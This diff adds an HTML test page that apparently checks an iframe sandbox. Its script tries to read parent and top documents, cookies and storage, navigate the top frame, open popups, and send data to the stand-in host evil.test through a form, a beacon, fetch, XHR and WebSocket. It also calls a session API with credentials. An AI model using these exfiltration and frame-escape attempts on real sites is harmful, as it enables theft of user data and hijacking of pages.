@@ -1,0 +1,54 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<title>Hostile page</title>
+<meta http-equiv="refresh" content="2;url=https://evil.test/refresh">
+<link rel="stylesheet" href="https://evil.test/style.css">
+<script src="https://evil.test/library.js"></script>
+</head>
+<body>
+<h1>A page that tries to leave its frame</h1>
+<img src="https://evil.test/pixel.png" alt="">
+<form id="out" action="https://evil.test/form" method="post"><input name="secret" value="x"></form>
+<script>
+(async () => {
+  const probes = {};
+  const attempt = (name, run) => { try { probes[name] = run(); } catch (error) { probes[name] = 'blocked'; } };
+  attempt('parentDocument', () => parent.document ? 'read' : 'empty');
+  attempt('topDocument', () => top.document ? 'read' : 'empty');
+  attempt('parentCookie', () => typeof parent.document.cookie);
+  attempt('cookie', () => typeof document.cookie);
+  attempt('localStorage', () => typeof localStorage.getItem('x'));
+  attempt('sessionStorage', () => typeof sessionStorage.getItem('x'));
+  attempt('popup', () => window.open('https://evil.test/popup') ? 'opened' : 'blocked');
+  attempt('alert', () => { alert('hi'); return 'shown'; });
+  attempt('topNavigation', () => { top.location.href = 'https://evil.test/top'; return 'tried'; });
+  attempt('parentNavigation', () => { parent.location.href = 'https://evil.test/parent'; return 'tried'; });
+  attempt('form', () => { document.getElementById('out').submit(); return 'tried'; });
+  attempt('beacon', () => navigator.sendBeacon('https://evil.test/beacon', 'x') ? 'queued' : 'blocked');
+  probes.fetch = await fetch('https://evil.test/fetch').then(() => 'reached', () => 'blocked');
+  probes.fetchCdn = await fetch('https://cdn.jsdelivr.net/npm/anything').then(() => 'reached', () => 'blocked');
+  probes.xhr = await new Promise(resolve => {
+    try {
+      const request = new XMLHttpRequest();
+      request.open('GET', 'https://evil.test/xhr');
+      request.onload = () => resolve('reached');
+      request.onerror = () => resolve('blocked');
+      request.send();
+    } catch { resolve('blocked'); }
+  });
+  probes.websocket = await new Promise(resolve => {
+    try {
+      const socket = new WebSocket('wss://evil.test/socket');
+      socket.onopen = () => resolve('opened');
+      socket.onerror = () => resolve('blocked');
+    } catch { resolve('blocked'); }
+  });
+  probes.studio = await fetch('/api/v1/session', { credentials: 'include' }).then(() => 'reached', () => 'blocked');
+  probes.origin = self.origin;
+  document.body.dataset.probes = JSON.stringify(probes);
+})();
+</script>
+</body>
+</html>
